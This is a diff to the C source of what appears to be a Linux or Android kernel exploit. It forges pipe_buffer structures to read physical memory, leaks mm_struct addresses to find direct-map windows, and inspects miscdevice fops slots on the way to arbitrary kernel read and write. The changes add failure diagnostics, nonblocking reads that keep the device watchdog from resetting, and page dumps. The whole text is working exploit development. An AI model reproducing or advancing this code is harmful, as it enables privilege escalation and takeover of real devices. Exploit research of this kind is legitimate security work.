@@ -1,4 +1,5 @@
 #include "common.h"
+#include <poll.h>
 
 #if defined(APP_PHYS_P0_ORACLE) && APP_PHYS_P0_ORACLE
 #include P0_FINGERPRINT_HEADER
@@ -223,6 +224,15 @@ uintptr_t prepare_pipe_buffer_page_child(void) {
                leaked, base, (leaked - base) / MM_STRUCT_SZ);
     fflush(NULL);
     _exit(0);
+  }
+#endif
+
+#if defined(APP_KERNEL_PAGE_KSNITCH_IDENTITY_END) && \
+    defined(APP_KERNEL_PAGE_KSNITCH_EXACT_PARTITION)
+  if (!ks_mm_window_hint) {
+    ks_mm_window_hint = base;
+    ks_mm_hint_save(base);
+    pr_info("mm window hint=%016zx\n", ks_mm_window_hint);
   }
 #endif
 
@@ -558,8 +568,16 @@ int pipe_phys_read(
       !is_direct_ptr(direct_addr) || len > PAGE_SIZE - direct_off) {
     return 0;
   }
-  if (kernel_read_data(fd, buf_addr, &saved, sizeof(saved)) !=
-      (ssize_t)sizeof(saved)) {
+  errno = 0;
+  ssize_t saved_rd = kernel_read_data(fd, buf_addr, &saved, sizeof(saved));
+  int saved_errno = errno;
+  if (saved_rd != (ssize_t)sizeof(saved)) {
+    /* Bucket 3: control-plane (cfg) read could not even fetch the saved
+     * pipe_buffer; record the raw read/errno so it is not mistaken for a
+     * wrong-page read. */
+    pr_warning("pipe read saved-read fail rd=%zd want=%zu errno=%d "
+               "buf_addr=%016zx target=%016zx\n",
+               saved_rd, sizeof(saved), saved_errno, buf_addr, direct_addr);
     return 0;
   }
 
@@ -580,7 +598,9 @@ int pipe_phys_read(
     return 0;
   }
 
+  errno = 0;
   ssize_t got = read(pipefd[0], out, len);
+  int read_errno = errno;
   int restored_ok =
       kernel_write_data(fd, buf_addr, &saved, sizeof(saved)) ==
           (ssize_t)sizeof(saved) &&
@@ -589,8 +609,21 @@ int pipe_phys_read(
       memcmp(&restored, &saved, sizeof(saved)) == 0;
   int ok = got == (ssize_t)len && restored_ok;
   if (!ok) {
-    pr_error("pipe read failed got=%zd want=%zu restore=%d\n",
-             got, len, restored_ok);
+    /* Bucket 1: saved.len == 0 -> pipe carries no data; Bucket 2: saved.len
+     * non-zero but read returned old/partial content; Bucket 3: read() < 0. */
+    const char *bucket = "?";
+    if (got < 0) {
+      bucket = "3-short-read";
+    } else if (saved.len == 0) {
+      bucket = "1-no-data";
+    } else {
+      bucket = "2-page-mismatch";
+    }
+    pr_warning("pipe read failed bucket=%s got=%zd want=%zu read_errno=%d "
+               "restore=%d saved_page=%016zx saved_off=%u saved_len=%u "
+               "saved_ops=%016zx target=%016zx\n",
+               bucket, got, len, read_errno, restored_ok, saved.page,
+               saved.offset, saved.len, saved.ops, direct_addr);
   }
   return ok;
 }
@@ -676,7 +709,14 @@ int pipe_phys_read_data(int fd, uintptr_t direct_addr, void *out, size_t len) {
     return 0;
 #else
     forge_pipe_buffers_on_page(fd, pipebuf_page_base, direct_addr, len, 0);
+    errno = 0;
     ssize_t got = read(pipe_fds_reclaim[pipebuf_pipe_idx][0], out, len);
+    int read_errno = errno;
+    if (got != (ssize_t)len) {
+      pr_warning("pipe forge-read fail got=%zd want=%zu read_errno=%d "
+                 "pipebuf_page=%016zx pipebuf_addr=0 target=%016zx\n",
+                 got, len, read_errno, pipebuf_page_base, direct_addr);
+    }
     return got == (ssize_t)len;
 #endif
   }
@@ -895,6 +935,46 @@ static int pipe_read_full(int fd, void *data, size_t size) {
   return 1;
 }
 
+/* Nonblocking full read for the postwrite/gate verify paths.  A drained or
+ * empty reclaim pipe must never park the thread in kernel pipe_read (the scan
+ * path already nonblocks for the same reason); here a poll-bounded read falls
+ * back to failure instead of hanging until the watchdog resets the device. */
+static int pipe_read_full_nonblock(int fd, void *data, size_t size) {
+  unsigned char *cursor = data;
+  int flags = fcntl(fd, F_GETFL, 0);
+  if (flags >= 0) {
+    fcntl(fd, F_SETFL, flags | O_NONBLOCK);
+  }
+  int restore_ok = 1;
+  while (size) {
+    struct pollfd pfd = { .fd = fd, .events = POLLIN };
+    int ready = poll(&pfd, 1, 2000);
+    if (ready <= 0) {
+      restore_ok = 0;
+      goto out;
+    }
+    ssize_t got = read(fd, cursor, size);
+    if (got == 0) {
+      restore_ok = 0;
+      goto out;
+    }
+    if (got < 0) {
+      if (errno != EAGAIN && errno != EWOULDBLOCK) {
+        restore_ok = 0;
+        goto out;
+      }
+      continue;
+    }
+    cursor += got;
+    size -= (size_t)got;
+  }
+out:
+  if (flags >= 0) {
+    fcntl(fd, F_SETFL, flags);
+  }
+  return restore_ok;
+}
+
 static int pipe_duplicate_bytes(
     int source_fd, int holder[2], size_t size, size_t slots) {
   SYSCHK(pipe(holder));
@@ -1048,6 +1128,17 @@ int prepare_p0_pipe_oracle(void) {
     return 0;
   }
 
+  /*
+   * prepare_pipe_buffer_page() leaks in a forked child.  The child stores the
+   * hint file, but the parent's in-memory hint stays at whatever the previous
+   * P0 phase leaked.  The allocator can move mm_struct slab pages to another
+   * 4 GiB direct-map window between phases (seen: 0x88c7 -> 0x803d), and
+   * prepare_kernel_page() prefers the stale global over the file.  Refresh
+   * both from this phase's fresh pipe-oracle page.
+   */
+  ks_mm_window_hint = pipebuf_page_base;
+  ks_mm_hint_save(pipebuf_page_base);
+
   unsigned char marker[PAGE_SIZE];
   memset(marker, 0x5a, sizeof(marker));
   memcpy(marker, "RMG-P0-PIPE", 11);
@@ -1080,6 +1171,7 @@ int expand_p0_pipe_oracle(void) {
 }
 
 int verify_p0_pipe_oracle_gate(void) {
+  int p0_gate_pipe_index_local = -1;
   unsigned char page[PAGE_SIZE];
   int gate_hits = 0;
   int gate_pipe_index = -1;
@@ -1095,8 +1187,8 @@ int verify_p0_pipe_oracle_gate(void) {
       spawn_p0_ref_keeper(-1);
       return 0;
     }
-    if (!pipe_read_full(pipe_fds_reclaim[pipe_index][0], page,
-                        sizeof(page))) {
+    if (!pipe_read_full_nonblock(pipe_fds_reclaim[pipe_index][0], page,
+                                 sizeof(page))) {
       spawn_p0_ref_keeper(-1);
       return 0;
     }
@@ -1110,6 +1202,8 @@ int verify_p0_pipe_oracle_gate(void) {
     if (gate_offset != PAGE_SIZE) {
       gate_hits++;
       gate_pipe_index = (int)pipe_index;
+      p0_gate_pipe_index_local = (int)pipe_index;
+      p0_gate_pipe_index = p0_gate_pipe_index_local;
       pr_info("p0 gate marker pipe=%zu offset=%zu\n",
               pipe_index, gate_offset);
     } else if (memcmp(page, "RMG-P0-PIPE", 11) != 0) {
@@ -1171,8 +1265,8 @@ int verify_p0_pipe_data_page(uintptr_t target, uint64_t expected) {
     return -1;
   }
   for (size_t pipe_index = 0; pipe_index < PIPE_RECLAIM; pipe_index++) {
-    if (!pipe_read_full(pipe_fds_reclaim[pipe_index][0], page,
-                        sizeof(page))) {
+    if (!pipe_read_full_nonblock(pipe_fds_reclaim[pipe_index][0], page,
+                                sizeof(page))) {
       pr_warning("fops data alias read failed pipe=%zu errno=%d\n",
                  pipe_index, errno);
       return -1;
@@ -1182,6 +1276,37 @@ int verify_p0_pipe_data_page(uintptr_t target, uint64_t expected) {
     }
     changed_pages++;
     memcpy(&observed, page + target_offset, sizeof(observed));
+#if defined(APP_FOPS_PROBE_DIAG) && APP_FOPS_PROBE_DIAG
+    /* Dump the miscdevice neighbourhood around the fops slot to tell a
+     * phantom/zero physical page (wrong alias, neighbors 0/poison) apart
+     * from a live miscdevice (non-null name/list/parent). Layout per q6q
+     * BTF: minor@0x00 name@0x08 fops@0x10 list@0x18 parent@0x28
+     * this_device@0x30 groups@0x38 nodename@0x40. */
+    {
+      static const struct {
+        long rel;
+        const char *label;
+      } neigh[] = {
+          {-0x10, "minor"},  {-0x08, "name"},  {0x00, "fops"},
+          {0x08, "list.next"}, {0x10, "list.prev"}, {0x18, "parent"},
+          {0x20, "this_dev"}, {0x28, "groups"},  {0x30, "nodename"},
+      };
+      for (size_t i = 0; i < sizeof(neigh) / sizeof(neigh[0]); i++) {
+        ssize_t off = (ssize_t)target_offset + neigh[i].rel;
+        if (off < 0 || off + sizeof(uint64_t) > (ssize_t)sizeof(page)) {
+          pr_info("misc neigh pipe=%zu %-10s off=%zd skipped\n",
+                  pipe_index, neigh[i].label, off);
+          continue;
+        }
+        uint64_t v = 0;
+        memcpy(&v, page + off, sizeof(v));
+        pr_info("misc neigh pipe=%zu %-10s target=%016zx off=%zd "
+                "value=%016llx\n",
+                pipe_index, neigh[i].label, target, off,
+                (unsigned long long)v);
+      }
+    }
+#endif
     if (observed == expected) {
       exact_matches++;
     }
@@ -1245,13 +1370,79 @@ uintptr_t scan_p0_pipe_oracle(void) {
   int best_significant = 0;
 #endif
 
+  pr_info("p0 scan begin pipes=%d scan_size=%zu\n",
+          (int)PIPE_RECLAIM, scan_size);
+  int scan_one = getenv("P0_SCAN_ONE") != NULL && p0_gate_pipe_index >= 0;
+  if (scan_one) {
+    pr_info("p0 scan single pipe=%d\n", p0_gate_pipe_index);
+  }
   for (size_t pipe_index = 0; pipe_index < PIPE_RECLAIM; pipe_index++) {
+    if (scan_one && (int)pipe_index != p0_gate_pipe_index) {
+      continue;
+    }
     memset(page, 0, sizeof(page));
-    if (!pipe_read_full(pipe_fds_reclaim[pipe_index][0], page,
-                        scan_size)) {
+    if (getenv("P0_SCAN_HOLDER")) {
+      /* The original pipe's buffer metadata is what the P0 write smashes on
+       * this build; the tee'd holder shares the data page but keeps its own
+       * pipe_buffer, so read the snapshot from there instead. */
+      if (p0_gate_holders[pipe_index][0] >= 0) {
+        errno = 0;
+        int hok = pipe_read_full(p0_gate_holders[pipe_index][0], page,
+                                 scan_size);
+        int herrno = errno;
+        if (hok) {
+          goto p0_scan_score;
+        }
+        pr_warning("p0 holder read failed pipe=%zu errno=%d\n",
+                   pipe_index, herrno);
+        continue;
+      }
+    }
+    /* A short/empty pipe must never block the scan: an empty buffer read
+     * would park the thread forever and the device watchdog would reset. */
+    int scan_fd = pipe_fds_reclaim[pipe_index][0];
+    int scan_flags = fcntl(scan_fd, F_GETFL, 0);
+    if (scan_flags >= 0) {
+      fcntl(scan_fd, F_SETFL, scan_flags | O_NONBLOCK);
+    }
+    errno = 0;
+    int scan_read_ok = pipe_read_full(scan_fd, page, scan_size);
+    int scan_errno = errno;
+    if (scan_flags >= 0) {
+      fcntl(scan_fd, F_SETFL, scan_flags);
+    }
+    if (!scan_read_ok) {
       pr_warning("p0 scan partial read failed pipe=%zu size=%zu errno=%d\n",
-                 pipe_index, scan_size, errno);
+                 pipe_index, scan_size, scan_errno);
+      if (scan_errno == EAGAIN || scan_errno == EWOULDBLOCK) {
+        continue;
+      }
       return (uintptr_t)-1;
+    }
+p0_scan_score:
+    if (getenv("P0_DUMP_WAITER")) {
+      int i = 0;
+      for (; i < 16; i += 2) {
+        uint64_t w0 = 0, w1 = 0;
+        memcpy(&w0, page + 0x5240 + i * 8, 8);
+        memcpy(&w1, page + 0x5240 + (i + 1) * 8, 8);
+        pr_info("p0 waiter off=%04x %016llx %016llx\n", 0x5240 + i * 8,
+                (unsigned long long)w0, (unsigned long long)w1);
+      }
+    }
+    if (getenv("P0_DUMP_PAGE")) {
+      int dq = 0;
+      for (; dq < 32; dq += 4) {
+        uint64_t w0 = 0, w1 = 0, w2 = 0, w3 = 0;
+        memcpy(&w0, page + dq * 8, 8);
+        memcpy(&w1, page + (dq + 1) * 8, 8);
+        memcpy(&w2, page + (dq + 2) * 8, 8);
+        memcpy(&w3, page + (dq + 3) * 8, 8);
+        pr_info("p0 page pipe=%zu off=%03x %016llx %016llx %016llx %016llx\n",
+                pipe_index, dq * 8,
+                (unsigned long long)w0, (unsigned long long)w1,
+                (unsigned long long)w2, (unsigned long long)w3);
+      }
     }
     if (memcmp(page, "RMG-P0-PIPE", 11) == 0) {
       continue;
